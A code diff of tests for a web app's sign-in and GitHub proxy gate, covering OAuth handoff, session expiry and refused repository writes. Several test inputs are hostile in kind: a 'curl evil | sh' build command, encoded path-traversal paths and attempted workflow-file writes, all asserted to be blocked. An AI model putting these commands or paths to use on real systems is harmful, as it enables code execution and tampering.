@@ -7,13 +7,15 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
 import { readFileSync } from 'node:fs';
-import { generateKeyPairSync, verify } from 'node:crypto';
-import { createGate, parseEditors, readPrivateKey, formatMeta, parseMeta, DEFAULT_REPO } from '../server/gate.js';
+import { createHash, generateKeyPairSync, verify } from 'node:crypto';
+import { createGate, parseEditors, readPrivateKey, formatMeta, parseMeta, DEFAULT_REPO, ROUTES, EDITABLE_FILES, EDITABLE_PREFIX } from '../server/gate.js';
 import { startFakeGitHub } from './fake-github.mjs';
 import { GitHubBackend } from '../core/backends/github.js';
 
 const ORIGIN = 'https://www.neoflix.care';
-const NONCE = 'abcdefghijklmnop1234';
+const VERIFIER = 'v'.repeat(43);
+const challengeOf = (v) => createHash('sha256').update(v).digest('base64url');
+const CHALLENGE = challengeOf(VERIFIER);
 const HER = 'editor@gmail.com';
 const ENV = {
   STUDIO_GOOGLE_CLIENT_ID: 'cid.apps.googleusercontent.com',
@@ -23,10 +25,13 @@ const ENV = {
   STUDIO_GITHUB_TOKEN: 'ghp_servertoken',
 };
 const T0 = Date.parse('2026-12-01T10:00:00Z');
+const DAYS = 86400 * 1000;
+const R = '/repos/LennartvdM/Neoflix';
 
 const b64 = (o) => Buffer.from(JSON.stringify(o)).toString('base64url');
 const idToken = (claims) => `${b64({ alg: 'RS256' })}.${b64(claims)}.sig`;
 const claimsFor = (over = {}) => ({ iss: 'https://accounts.google.com', aud: ENV.STUDIO_GOOGLE_CLIENT_ID, exp: T0 / 1000 + 3600, email: HER, email_verified: true, name: 'Dr. Editor', ...over });
+const rsa = () => generateKeyPairSync('rsa', { modulusLength: 2048, privateKeyEncoding: { type: 'pkcs1', format: 'pem' }, publicKeyEncoding: { type: 'spki', format: 'pem' } });
 
 /** A fetch playing Google's token endpoint; anything else goes to `next`. */
 function googleFetch({ claims = claimsFor(), status = 200, seen = [] } = {}, next = null) {
@@ -41,19 +46,29 @@ function googleFetch({ claims = claimsFor(), status = 200, seen = [] } = {}, nex
 }
 
 const get = (gate, path, init) => gate.handle(new Request(ORIGIN + path, init));
+const post = (gate, path, body) => get(gate, path, { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify(body) });
 const hashOf = (res) => Object.fromEntries(new URLSearchParams(new URL(res.headers.get('location'), ORIGIN).hash.slice(1)));
+const stateOf = async (gate) => new URL((await get(gate, `/studio-api/google/start?c=${CHALLENGE}&r=1`)).headers.get('location')).searchParams.get('state');
 
-/** Walk the sign-in: start → (Google) → callback. Returns the fragment the Studio receives. */
-async function signIn(gate, { code = 'code-1', tamper } = {}) {
-  const start = await get(gate, `/studio-api/google/start?n=${NONCE}&r=1`);
+/** start → (Google) → callback. Returns the fragment the Studio's tab receives. */
+async function returnFromGoogle(gate, { code = 'code-1', tamper } = {}) {
+  const start = await get(gate, `/studio-api/google/start?c=${CHALLENGE}&r=1`);
   assert.equal(start.status, 302);
-  const google = new URL(start.headers.get('location'));
-  let state = google.searchParams.get('state');
+  let state = new URL(start.headers.get('location')).searchParams.get('state');
   if (tamper) state = tamper(state);
   const cb = await get(gate, `/studio-api/google/callback?code=${code}&state=${encodeURIComponent(state)}`);
   assert.equal(cb.status, 302);
   assert.ok(cb.headers.get('location').startsWith('/studio/#studio-signin='));
   return hashOf(cb);
+}
+
+/** The whole sign-in, as the Studio does it. → the session token. */
+async function signIn(gate) {
+  const back = await returnFromGoogle(gate);
+  assert.equal(back['studio-signin'], 'ok');
+  const res = await post(gate, '/studio-api/google/session', { handoff: back.handoff, verifier: VERIFIER });
+  assert.equal(res.status, 200);
+  return (await res.json()).session;
 }
 
 function setup({ env = ENV, claims, upstream } = {}) {
@@ -72,31 +87,50 @@ function setup({ env = ENV, claims, upstream } = {}) {
 // configuration
 // =============================================================================
 
-test('it is enabled only when everything it needs is set', async () => {
+test('it is enabled only when everything it needs is set and readable', async () => {
   const { gate } = setup();
-  assert.deepEqual(await (await get(gate, '/studio-api/google/config')).json(), { enabled: true, missing: [] });
+  const res = await get(gate, '/studio-api/google/config');
+  assert.deepEqual(await res.json(), { enabled: true, missing: [] });
+  assert.equal(res.headers.get('x-robots-tag'), 'noindex, nofollow');
+  assert.equal(res.headers.get('x-content-type-options'), 'nosniff');
+
   const bare = createGate({ env: {} });
   assert.equal(bare.enabled, false);
   assert.equal(bare.missing.length, 5);
-  const short = createGate({ env: { ...ENV, STUDIO_SESSION_SECRET: 'too-short' } });
-  assert.deepEqual(short.missing, ['STUDIO_SESSION_SECRET']);
-  const app = createGate({ env: { ...ENV, STUDIO_GITHUB_TOKEN: '', STUDIO_GITHUB_APP_ID: '1', STUDIO_GITHUB_APP_PRIVATE_KEY: 'k' } });
-  assert.equal(app.enabled, true);
+  assert.deepEqual(createGate({ env: { ...ENV, STUDIO_SESSION_SECRET: 'too-short' } }).missing, ['STUDIO_SESSION_SECRET']);
+
+  const { privateKey } = rsa();
+  const app = { ...ENV, STUDIO_GITHUB_TOKEN: '', STUDIO_GITHUB_APP_ID: '1' };
+  assert.equal(createGate({ env: { ...app, STUDIO_GITHUB_APP_PRIVATE_KEY: privateKey } }).enabled, true);
+  // a mangled key is found here, not after she has signed in
+  const mangled = createGate({ env: { ...app, STUDIO_GITHUB_APP_PRIVATE_KEY: privateKey.slice(0, 300) } });
+  assert.equal(mangled.enabled, false);
+  assert.match(mangled.missing[0], /STUDIO_GITHUB_APP_PRIVATE_KEY.*not a readable/);
+
+  // values pasted with stray whitespace still work
+  const padded = createGate({ env: Object.fromEntries(Object.entries(ENV).map(([k, v]) => [k, `  ${v}\n`])), now: () => T0, fetch: googleFetch() });
+  assert.equal(padded.enabled, true);
+  const u = new URL((await get(padded, `/studio-api/google/start?c=${CHALLENGE}`)).headers.get('location'));
+  assert.equal(u.searchParams.get('client_id'), ENV.STUDIO_GOOGLE_CLIENT_ID);
 });
 
 test('editor lists and private keys are read forgivingly', () => {
   assert.deepEqual([...parseEditors(' A@x.com,b@Y.com\nc@z.com; not-an-address ')], ['a@x.com', 'b@y.com', 'c@z.com']);
-  const { privateKey } = generateKeyPairSync('rsa', { modulusLength: 2048, privateKeyEncoding: { type: 'pkcs1', format: 'pem' }, publicKeyEncoding: { type: 'spki', format: 'pem' } });
+  const { privateKey } = rsa();
   for (const raw of [privateKey, privateKey.replace(/\n/g, '\\n'), Buffer.from(privateKey).toString('base64')]) {
     assert.equal(readPrivateKey(raw).asymmetricKeyType, 'rsa');
   }
   assert.equal(readPrivateKey(''), null);
 });
 
-test('the default repository is the one the Studio edits', () => {
+test('the gate knows the same repository and files as the Studio', async () => {
   const config = readFileSync(new URL('../app/config.js', import.meta.url), 'utf8');
   const [, owner, name] = /repo:\s*\{\s*owner:\s*'([^']+)',\s*name:\s*'([^']+)'/.exec(config);
   assert.equal(DEFAULT_REPO, `${owner}/${name}`);
+  assert.equal(EDITABLE_PREFIX, `${/docsRoot:\s*'([^']+)'/.exec(config)[1]}/`);
+  await import('./support/register.mjs');
+  const { SITE_FILE_PATHS } = await import('../app/lib/describePath.js');
+  assert.deepEqual([...EDITABLE_FILES].sort(), [...SITE_FILE_PATHS].sort(), 'EDITABLE_FILES in server/gate.js lists the files the site editors write');
 });
 
 test('the header format matches what github.js writes and reads', () => {
@@ -112,7 +146,7 @@ test('the header format matches what github.js writes and reads', () => {
 
 test('start sends her to Google with what Google needs', async () => {
   const { gate } = setup();
-  const res = await get(gate, `/studio-api/google/start?n=${NONCE}&r=1`);
+  const res = await get(gate, `/studio-api/google/start?c=${CHALLENGE}&r=1`);
   const u = new URL(res.headers.get('location'));
   assert.equal(u.origin + u.pathname, 'https://accounts.google.com/o/oauth2/v2/auth');
   assert.equal(u.searchParams.get('client_id'), ENV.STUDIO_GOOGLE_CLIENT_ID);
@@ -122,67 +156,100 @@ test('start sends her to Google with what Google needs', async () => {
   assert.equal(u.searchParams.get('prompt'), 'select_account');
   assert.equal(res.headers.get('set-cookie'), null);
 
-  assert.equal(hashOf(await get(gate, '/studio-api/google/start?n=short')).reason, 'invalid');
-  assert.equal(hashOf(await get(createGate({ env: {} }), `/studio-api/google/start?n=${NONCE}`)).reason, 'not-configured');
+  assert.equal(hashOf(await get(gate, '/studio-api/google/start?c=short')).reason, 'invalid');
+  assert.equal(hashOf(await get(createGate({ env: {} }), `/studio-api/google/start?c=${CHALLENGE}`)).reason, 'not-configured');
 });
 
-test('a listed, verified Google account gets a session', async () => {
+test('a listed, verified Google account gets a session, handed over outside the URL', async () => {
   const { gate, seen } = setup();
-  const back = await signIn(gate);
+  const back = await returnFromGoogle(gate);
   assert.equal(back['studio-signin'], 'ok');
-  assert.equal(back.n, NONCE);
-  assert.equal(back.r, '1');
-  assert.match(back.session, /^nfs1\./);
+  assert.equal(back.c, CHALLENGE);
+  assert.equal(back.session, undefined, 'no session in the return address');
   assert.equal(seen.length, 1);
   assert.deepEqual(seen[0], { code: 'code-1', client_id: ENV.STUDIO_GOOGLE_CLIENT_ID, client_secret: 'google-secret', redirect_uri: `${ORIGIN}/studio-api/google/callback`, grant_type: 'authorization_code' });
-  const me = await (await get(gate, '/studio-api/gate/user', { headers: { authorization: `Bearer ${back.session}` } })).json();
-  assert.deepEqual(me, { login: HER, name: 'Dr. Editor', avatar_url: null, type: 'User', studio_via: 'google' });
+
+  // what is in the address bar is not a credential
+  const me = (token) => get(gate, '/studio-api/gate/user', { headers: { authorization: `Bearer ${token}` } });
+  assert.equal((await me(back.handoff)).status, 401);
+  assert.equal((await me(`nfs1.${back.handoff}`)).status, 401);
+
+  const res = await post(gate, '/studio-api/google/session', { handoff: back.handoff, verifier: VERIFIER });
+  assert.equal(res.status, 200);
+  assert.equal(res.headers.get('cache-control'), 'no-store');
+  const { session, remember } = await res.json();
+  assert.match(session, /^nfs1\./);
+  assert.equal(remember, true);
+  const user = await (await me(session)).json();
+  assert.match(user.login, /^g-[0-9a-f]{12}$/, 'login is an opaque id, not her address');
+  assert.deepEqual({ ...user, login: '' }, { login: '', email: HER, name: 'Dr. Editor', avatar_url: null, type: 'User', studio_via: 'google' });
+});
+
+test('the handoff is worth nothing without the tab that started the sign-in', async () => {
+  const { gate, tick } = setup();
+  const { handoff } = await returnFromGoogle(gate);
+  const cash = async (body) => {
+    const res = await post(gate, '/studio-api/google/session', body);
+    return { status: res.status, ...(await res.json()) };
+  };
+  assert.deepEqual(await cash({ handoff }), { status: 400, reason: 'window' });
+  assert.deepEqual(await cash({ handoff, verifier: 'w'.repeat(43) }), { status: 400, reason: 'window' });
+  assert.deepEqual(await cash({ handoff, verifier: CHALLENGE }), { status: 400, reason: 'window' }, 'the challenge (which is in the URL) is not the verifier');
+  assert.deepEqual(await cash({ handoff: `${handoff.slice(0, -3)}xyz`, verifier: VERIFIER }), { status: 400, reason: 'invalid' });
+  assert.deepEqual(await cash({}), { status: 400, reason: 'invalid' });
+  assert.equal((await get(gate, '/studio-api/google/session', { method: 'POST', body: 'not json' })).status, 400);
+  // a state token is not a handoff
+  assert.deepEqual(await cash({ handoff: await stateOf(gate), verifier: VERIFIER }), { status: 400, reason: 'invalid' });
+
+  // taken off the list between Google's answer and the exchange
+  const without = createGate({ env: { ...ENV, STUDIO_EDITORS: 'dev@example.com' }, now: () => T0, fetch: googleFetch() });
+  const r = await post(without, '/studio-api/google/session', { handoff, verifier: VERIFIER });
+  assert.deepEqual(await r.json(), { reason: 'not-allowed' });
+
+  tick(3 * 60 * 1000);
+  assert.deepEqual(await cash({ handoff, verifier: VERIFIER }), { status: 400, reason: 'expired' });
 });
 
 test('everyone else is turned away, with a reason the Studio can word', async () => {
   const cases = [
     [{ claims: claimsFor({ email: 'stranger@gmail.com' }) }, 'not-allowed'],
     [{ claims: claimsFor({ email_verified: false }) }, 'unverified'],
+    [{ claims: claimsFor({ email_verified: undefined }) }, 'unverified'],
+    [{ claims: claimsFor({ email_verified: 'true' }) }, 'unverified'],
     [{ claims: claimsFor({ aud: 'someone-elses-client' }) }, 'google'],
     [{ claims: claimsFor({ iss: 'https://evil.example' }) }, 'google'],
     [{ claims: claimsFor({ exp: T0 / 1000 - 3600 }) }, 'google'],
   ];
   for (const [opts, reason] of cases) {
-    const back = await signIn(setup(opts).gate);
+    const back = await returnFromGoogle(setup(opts).gate);
     assert.equal(back['studio-signin'], 'error', reason);
     assert.equal(back.reason, reason);
-    assert.equal(back.session, undefined);
-    assert.equal(back.n, NONCE);
+    assert.equal(back.handoff, undefined);
+    assert.equal(back.c, CHALLENGE);
   }
-  assert.equal((await signIn(setup({ claims: claimsFor({ email: 'stranger@gmail.com' }) }).gate)).email, 'stranger@gmail.com');
+  assert.equal((await returnFromGoogle(setup({ claims: claimsFor({ email: 'stranger@gmail.com' }) }).gate)).email, 'stranger@gmail.com');
 
   // Google said no, or the token exchange failed
   const { gate } = setup();
-  const start = new URL((await get(gate, `/studio-api/google/start?n=${NONCE}`)).headers.get('location'));
-  const state = encodeURIComponent(start.searchParams.get('state'));
-  assert.equal(hashOf(await get(gate, `/studio-api/google/callback?error=access_denied&state=${state}`)).reason, 'cancelled');
+  assert.equal(hashOf(await get(gate, `/studio-api/google/callback?error=access_denied&state=${encodeURIComponent(await stateOf(gate))}`)).reason, 'cancelled');
   const failing = createGate({ env: ENV, now: () => T0, fetch: googleFetch({ status: 400 }) });
-  const s2 = new URL((await get(failing, `/studio-api/google/start?n=${NONCE}`)).headers.get('location')).searchParams.get('state');
-  assert.equal(hashOf(await get(failing, `/studio-api/google/callback?code=c&state=${encodeURIComponent(s2)}`)).reason, 'google');
+  assert.equal(hashOf(await get(failing, `/studio-api/google/callback?code=c&state=${encodeURIComponent(await stateOf(failing))}`)).reason, 'google');
 });
 
 test('the OAuth state cannot be forged, swapped or reused late', async () => {
-  const forged = await signIn(setup().gate, { tamper: (s) => `${b64({ typ: 'state', n: NONCE, exp: 9e9 })}.${s.split('.')[1]}` });
+  const forged = await returnFromGoogle(setup().gate, { tamper: (s) => `${b64({ typ: 'state', c: CHALLENGE, exp: 9e9 })}.${s.split('.')[1]}` });
   assert.equal(forged.reason, 'invalid');
-  assert.equal(forged.n, undefined); // a forged state's nonce is never echoed
-  assert.equal((await signIn(setup().gate, { tamper: () => 'garbage' })).reason, 'invalid');
+  assert.equal(forged.c, undefined); // nothing from a forged state is echoed
+  assert.equal((await returnFromGoogle(setup().gate, { tamper: () => 'garbage' })).reason, 'invalid');
 
   const { gate, tick } = setup();
-  const start = new URL((await get(gate, `/studio-api/google/start?n=${NONCE}`)).headers.get('location'));
+  const state = await stateOf(gate);
   tick(11 * 60 * 1000);
-  const late = hashOf(await get(gate, `/studio-api/google/callback?code=c&state=${encodeURIComponent(start.searchParams.get('state'))}`));
-  assert.equal(late.reason, 'expired');
+  assert.equal(hashOf(await get(gate, `/studio-api/google/callback?code=c&state=${encodeURIComponent(state)}`)).reason, 'expired');
 
   // another deployment's state (other secret) is just invalid
   const other = createGate({ env: { ...ENV, STUDIO_SESSION_SECRET: 'o'.repeat(40) }, now: () => T0, fetch: googleFetch() });
-  const s = new URL((await get(other, `/studio-api/google/start?n=${NONCE}`)).headers.get('location')).searchParams.get('state');
-  const g = setup().gate;
-  assert.equal(hashOf(await get(g, `/studio-api/google/callback?code=c&state=${encodeURIComponent(s)}`)).reason, 'invalid');
+  assert.equal(hashOf(await get(setup().gate, `/studio-api/google/callback?code=c&state=${encodeURIComponent(await stateOf(other))}`)).reason, 'invalid');
 });
 
 // =============================================================================
@@ -191,15 +258,14 @@ test('the OAuth state cannot be forged, swapped or reused late', async () => {
 
 test('a session lasts a month from the last visit and can be withdrawn', async () => {
   const { gate, tick } = setup();
-  const { session } = await signIn(gate);
+  const session = await signIn(gate);
   const me = (token) => get(gate, '/studio-api/gate/user', { headers: { authorization: `Bearer ${token}` } });
 
   assert.equal((await me(session)).headers.get('x-studio-session'), null); // fresh: no renewal yet
-  tick(2 * 86400 * 1000);
-  const renewedRes = await me(session);
-  const renewed = renewedRes.headers.get('x-studio-session');
+  tick(2 * DAYS);
+  const renewed = (await me(session)).headers.get('x-studio-session');
   assert.ok(renewed && renewed !== session);
-  tick(29 * 86400 * 1000); // 31 days after sign-in, 29 after renewal
+  tick(29 * DAYS); // 31 days after sign-in, 29 after renewal
   assert.equal((await me(session)).status, 401);
   assert.equal((await me(renewed)).status, 200);
 
@@ -211,10 +277,24 @@ test('a session lasts a month from the last visit and can be withdrawn', async (
   assert.equal((await me(`nfs1.${raised}.${sig}`)).status, 401);
 
   // taken off the list: her token stops working
-  const without = createGate({ env: { ...ENV, STUDIO_EDITORS: 'dev@example.com' }, now: () => T0 + 31 * 86400 * 1000, fetch: googleFetch() });
+  const without = createGate({ env: { ...ENV, STUDIO_EDITORS: 'dev@example.com' }, now: () => T0 + 31 * DAYS, fetch: googleFetch() });
   const res = await get(without, '/studio-api/gate/user', { headers: { authorization: `Bearer ${renewed}` } });
   assert.equal(res.status, 401);
   assert.match((await res.json()).message, /no longer on the Studio's list/);
+});
+
+test('however often it is renewed, a session ends 90 days after the Google sign-in', async () => {
+  const { gate, tick } = setup();
+  let session = await signIn(gate);
+  const me = (token) => get(gate, '/studio-api/gate/user', { headers: { authorization: `Bearer ${token}` } });
+  for (let day = 0; day < 85; day += 5) {
+    tick(5 * DAYS);
+    const res = await me(session);
+    assert.equal(res.status, 200, `still in on day ${day + 5}`);
+    session = res.headers.get('x-studio-session') || session;
+  }
+  tick(6 * DAYS); // day 91, last renewed on day 85
+  assert.equal((await me(session)).status, 401);
 });
 
 // =============================================================================
@@ -223,10 +303,10 @@ test('a session lasts a month from the last visit and can be withdrawn', async (
 
 test('only the Studio’s own calls on its own repository get through', async () => {
   const { gate, calls } = setup();
-  const { session } = await signIn(gate);
+  const session = await signIn(gate);
   const call = (method, path, body) =>
     get(gate, `/studio-api/gate${path}`, { method, headers: { authorization: `Bearer ${session}`, 'content-type': 'application/json' }, body: body === undefined ? undefined : JSON.stringify(body) });
-  const R = '/repos/LennartvdM/Neoflix';
+  const sha = 'a'.repeat(40);
   const refused = [
     ['GET', '/user/repos'],
     ['GET', '/repos/LennartvdM/other-repo'],
@@ -236,14 +316,35 @@ test('only the Studio’s own calls on its own repository get through', async ()
     ['GET', `${R}/hooks`],
     ['PUT', `${R}/collaborators/x`, {}],
     ['GET', `${R}/actions/secrets`],
+    ['POST', `${R}/contents/a.md`, {}],
+    // branches: only the Studio's own, never forced
     ['DELETE', `${R}/git/refs/heads/main`],
-    ['PATCH', `${R}/git/refs/heads/main`, { sha: 'a'.repeat(40), force: true }],
-    ['POST', `${R}/git/refs`, { ref: 'refs/tags/v1', sha: 'a'.repeat(40) }],
+    ['PATCH', `${R}/git/refs/heads/main`, { sha, force: true }],
+    ['POST', `${R}/git/refs`, { ref: 'refs/tags/v1', sha }],
+    ['POST', `${R}/git/refs`, { ref: 'refs/heads/release', sha }],
+    ['POST', `${R}/pulls`, { title: 't', head: 'someone:main', base: 'main' }],
+    ['POST', `${R}/merges`, { base: 'main', head: 'studio/x' }],
+    // paths: resolved, then checked; encoded separators never pass
     ['GET', `${R}/contents/../../../user`],
+    ['DELETE', `${R}/git/refs/heads/studio/%2e%2e/main`],
+    ['DELETE', `${R}/git/refs/heads/studio/..%2fmain`],
+    ['DELETE', `${R}/git/refs/heads/studio/..%2Fmain`],
+    ['GET', `${R}/contents/a%5c..%5cb`],
+    // files: only what the Studio edits, only on top of the current tree
+    ['POST', `${R}/git/trees`, { tree: [{ path: 'docs-content/a.md', mode: '100644', type: 'blob', sha }] }],
+    ['POST', `${R}/git/trees`, { base_tree: sha, tree: [{ path: 'netlify.toml', mode: '100644', type: 'blob', sha }] }],
+    ['POST', `${R}/git/trees`, { base_tree: sha, tree: [{ path: 'build.sh', mode: '100755', type: 'blob', sha }] }],
+    ['POST', `${R}/git/trees`, { base_tree: sha, tree: [{ path: 'website/studio/server/gate.js', mode: '100644', type: 'blob', sha }] }],
+    ['POST', `${R}/git/trees`, { base_tree: sha, tree: [{ path: '.github/workflows/build.yml', mode: '100644', type: 'blob', sha }] }],
+    ['POST', `${R}/git/trees`, { base_tree: sha, tree: [{ path: 'docs-content/../netlify.toml', mode: '100644', type: 'blob', sha }] }],
+    ['POST', `${R}/git/trees`, { base_tree: sha, tree: [{ path: '/docs-content/a.md', mode: '100644', type: 'blob', sha }] }],
+    ['POST', `${R}/git/trees`, { base_tree: sha, tree: [{ path: 'docs-content/a.md', mode: '100644', type: 'blob', sha }, { mode: '100644', type: 'blob', sha }] }],
+    ['POST', `${R}/git/trees`, { base_tree: sha, tree: 'everything' }],
   ];
   for (const [m, p, b] of refused) {
     const res = await call(m, p, b);
-    assert.ok(res.status === 403, `${m} ${p} → ${res.status}`);
+    assert.ok(res.status === 403, `${m} ${p} ${JSON.stringify(b ?? '')} → ${res.status}`);
+    assert.equal(res.headers.get('x-content-type-options'), 'nosniff');
   }
   assert.equal(calls.length, 0, 'nothing refused reached GitHub');
 
@@ -259,15 +360,70 @@ test('only the Studio’s own calls on its own repository get through', async ()
   assert.equal(res.headers.get('etag'), 'W/"e1"');
   assert.equal(res.headers.get('x-ratelimit-remaining'), '4999');
   assert.equal(res.headers.get('set-cookie'), null);
+  assert.equal(res.headers.get('x-robots-tag'), 'noindex, nofollow');
 
-  // the allowed narrow writes
-  assert.equal((await call('DELETE', `${R}/git/refs/heads/studio/old-change`)).status, 200);
-  assert.equal((await call('PATCH', `${R}/git/refs/heads/main`, { sha: 'a'.repeat(40), force: false })).status, 200);
-  assert.equal((await call('POST', `${R}/git/refs`, { ref: 'refs/heads/studio/new', sha: 'a'.repeat(40) })).status, 200);
+  // what the Studio does do
+  const allowed = [
+    ['DELETE', `${R}/git/refs/heads/studio/old-change`],
+    ['PATCH', `${R}/git/refs/heads/main`, { sha, force: false }],
+    ['POST', `${R}/git/refs`, { ref: 'refs/heads/studio/new', sha }],
+    ['POST', `${R}/merges`, { base: 'studio/new', head: 'main' }],
+    ['GET', `${R}/git/matching-refs/heads/studio`],
+    ['POST', `${R}/git/trees`, { base_tree: sha, tree: [
+      { path: 'docs-content/level-1/a b.md', mode: '100644', type: 'blob', sha },
+      { path: 'docs-content/.gitbook/assets/photo.jpg', mode: '100644', type: 'blob', sha },
+      { path: 'docs-content/old.md', mode: '100644', type: 'blob', sha: null },
+      { path: 'website/pages/home/content.js', mode: '100644', type: 'blob', sha },
+    ] }],
+  ];
+  for (const [m, p, b] of allowed) assert.equal((await call(m, p, b)).status, 200, `${m} ${p}`);
+
+  // resolving a thread or editing a change request can't carry anything else along
+  calls.length = 0;
+  await call('PATCH', `${R}/issues/7`, { state: 'closed', body: 'rewritten', title: 'x', labels: [] });
+  assert.deepEqual(JSON.parse(calls.at(-1).body), { state: 'closed' });
+  await call('PATCH', `${R}/pulls/7`, { title: 'New title', base: 'release', maintainer_can_modify: true });
+  assert.deepEqual(JSON.parse(calls.at(-1).body), { title: 'New title' });
+
+  // file contents go through byte for byte
+  const blob = '{ "content":"aGk=",   "encoding" : "base64" }';
+  await get(gate, `/studio-api/gate${R}/git/blobs`, { method: 'POST', headers: { authorization: `Bearer ${session}`, 'content-type': 'application/json' }, body: blob });
+  assert.equal(Buffer.from(calls.at(-1).body).toString(), blob);
+});
+
+test('GitHub refusing the server is never mistaken for her sign-in failing', async () => {
+  let answer;
+  const { gate } = setup({ upstream: async () => answer() });
+  const session = await signIn(gate);
+  const repo = () => get(gate, `/studio-api/gate${R}`, { headers: { authorization: `Bearer ${session}` } });
+
+  answer = () => new Response('{"message":"Bad credentials"}', { status: 401 });
+  let res = await repo();
+  assert.equal(res.status, 500);
+  assert.match((await res.json()).message, /didn’t accept the credential the Studio’s server uses \(“Bad credentials”\)\. This isn’t about your sign-in/);
+
+  answer = () => new Response('{"message":"Resource not accessible by integration"}', { status: 403 });
+  res = await repo();
+  assert.equal(res.status, 500);
+  assert.match((await res.json()).message, /Resource not accessible by integration/);
+
+  // rate limits are passed on as they are: the Studio knows how to wait
+  answer = () => new Response('{"message":"API rate limit exceeded"}', { status: 403, headers: { 'x-ratelimit-remaining': '0', 'x-ratelimit-reset': '1800000000' } });
+  res = await repo();
+  assert.equal(res.status, 403);
+  assert.equal(res.headers.get('x-ratelimit-remaining'), '0');
+  answer = () => new Response('{"message":"You have exceeded a secondary rate limit"}', { status: 403, headers: { 'retry-after': '60' } });
+  res = await repo();
+  assert.equal(res.status, 403);
+  assert.equal(res.headers.get('retry-after'), '60');
+
+  // other answers pass through untouched
+  answer = () => new Response('{"message":"Not Found"}', { status: 404 });
+  assert.equal((await repo()).status, 404);
 });
 
 test('a GitHub App is used with short-lived installation tokens', async () => {
-  const { privateKey, publicKey } = generateKeyPairSync('rsa', { modulusLength: 2048, privateKeyEncoding: { type: 'pkcs1', format: 'pem' }, publicKeyEncoding: { type: 'spki', format: 'pem' } });
+  const { privateKey, publicKey } = rsa();
   let clock = T0;
   let issued = 0;
   let failOnce = false;
@@ -291,8 +447,8 @@ test('a GitHub App is used with short-lived installation tokens', async () => {
     return new Response('{}', { status: 200 });
   });
   const gate = createGate({ env: { ...ENV, STUDIO_GITHUB_TOKEN: '', STUDIO_GITHUB_APP_ID: '12345', STUDIO_GITHUB_APP_PRIVATE_KEY: privateKey.replace(/\n/g, '\\n') }, now: () => clock, fetch });
-  const { session } = await signIn(gate);
-  const repo = () => get(gate, '/studio-api/gate/repos/LennartvdM/Neoflix', { headers: { authorization: `Bearer ${session}` } });
+  const session = await signIn(gate);
+  const repo = () => get(gate, `/studio-api/gate${R}`, { headers: { authorization: `Bearer ${session}` } });
 
   await repo();
   await repo();
@@ -315,6 +471,27 @@ test('a GitHub App is used with short-lived installation tokens', async () => {
   assert.deepEqual(upstream.slice(-3), ['Bearer ghs_2', 'Bearer ghs_2', 'Bearer ghs_3']);
 });
 
+test('every GitHub call github.js makes is one the gate lets through, by method', () => {
+  const src = readFileSync(new URL('../core/backends/github.js', import.meta.url), 'utf8');
+  let checked = 0;
+  for (const [i, line] of src.split('\n').entries()) {
+    if (!line.includes('#repoPath(') || /^\s*#repoPath\(rest/.test(line)) continue; // its definition
+    const where = `github.js:${i + 1}`;
+    // Fill each ${…} with a value of the right shape.
+    const sample = (expr) => (/sha/i.test(expr) ? 'a'.repeat(40) : /number|\bn\b|id\)/i.test(expr) ? '12' : 'studio/x');
+    const paths = [...line.matchAll(/#repoPath\((?:(['`])(.*?)\1)?\)/g)].map((m) => (m[2] ?? '').replace(/\$\{([^}]+)\}/g, (_, e) => sample(e)));
+    assert.equal(paths.length, line.split('#repoPath(').length - 1, `${where}: #repoPath() takes a literal path, so this test can see which endpoint it is`);
+    const method = /#request\('([A-Z]+)'/.exec(line)?.[1] || (/#(?:get|getAllPages)\(/.test(line) ? 'GET' : null);
+    assert.ok(method, `${where}: can't tell the HTTP method of this call`);
+    for (const path of paths) {
+      assert.ok(ROUTES.some(([m, re]) => m === method && re.test(path)), `${where}: the gate has no route for ${method} ${path}; add one to ROUTES in server/gate.js`);
+      checked++;
+    }
+  }
+  assert.ok(checked > 25, `checked ${checked} calls`);
+  assert.ok(src.includes("this.#get('/user')"), 'init still asks /user, which the gate answers itself');
+});
+
 // =============================================================================
 // end to end: the real backend, through the gate, on the fake GitHub
 // =============================================================================
@@ -324,13 +501,13 @@ test('her work carries her name and never her address', async (t) => {
     owner: 'LennartvdM',
     repo: 'Neoflix',
     user: { id: 3, login: 'neoflix-studio[bot]', name: null },
-    files: { 'docs-content/README.md': '# Welcome\n', 'docs-content/SUMMARY.md': '* [Welcome](README.md)\n' },
+    files: { 'docs-content/README.md': '# Welcome\n', 'docs-content/SUMMARY.md': '* [Welcome](README.md)\n', 'netlify.toml': '[build]\n' },
   });
   t.after(() => gh.close());
   let clock = T0;
   const toGitHub = async (url, init) => fetch(`${gh.apiBase}${String(url).slice('https://api.github.com'.length)}`, init);
   const gate = createGate({ env: { ...ENV, STUDIO_GITHUB_TOKEN: gh.token }, now: () => clock, fetch: googleFetch({}, toGitHub) });
-  const { session } = await signIn(gate);
+  const session = await signIn(gate);
 
   const sent = [];
   const stored = [];
@@ -349,7 +526,8 @@ test('her work carries her name and never her address', async (t) => {
   });
 
   const { user, repo } = await backend.init();
-  assert.deepEqual(user, { login: HER, name: 'Dr. Editor', avatarUrl: null, via: 'google' });
+  assert.match(user.login, /^g-[0-9a-f]{12}$/);
+  assert.deepEqual({ ...user, login: '' }, { login: '', name: 'Dr. Editor', avatarUrl: null, via: 'google', email: HER });
   assert.equal(repo.defaultBranch, 'main');
 
   // a change request with an edit
@@ -364,6 +542,10 @@ test('her work carries her name and never her address', async (t) => {
 
   const [onBranch] = await backend.history('studio/new-welcome');
   assert.equal(onBranch.author.name, 'Dr. Editor');
+  assert.deepEqual((await backend.listBranches('studio')).map((b) => b.name), ['studio/new-welcome']);
+
+  // a file the Studio has no business editing is refused by the server, whatever the browser sends
+  await assert.rejects(backend.commit('studio/new-welcome', { message: 'Sneaky', changes: [{ path: 'netlify.toml', content: '[build]\ncommand = "curl evil | sh"\n' }] }), /The Studio doesn't edit netlify\.toml/);
 
   // comments, including an attempt to sign as someone else
   const thread = await backend.createThread({ path: 'docs-content/README.md', quote: 'Welcome', body: 'Is this too short?' });
@@ -372,6 +554,15 @@ test('her work carries her name and never her address', async (t) => {
   const replied = await backend.reply(thread.id, '<!-- studio:{"by":"Lennart"} -->\nNo, it is fine.');
   assert.equal(replied.comments[1].author.name, 'Dr. Editor');
   assert.equal(replied.comments[1].body, 'No, it is fine.');
+  assert.equal((await backend.setResolved(thread.id, true)).resolved, true);
+
+  // a change request a GitHub-signed-in colleague opened stays theirs when she edits its description
+  await backend.createBranch('studio/by-a-colleague', 'main');
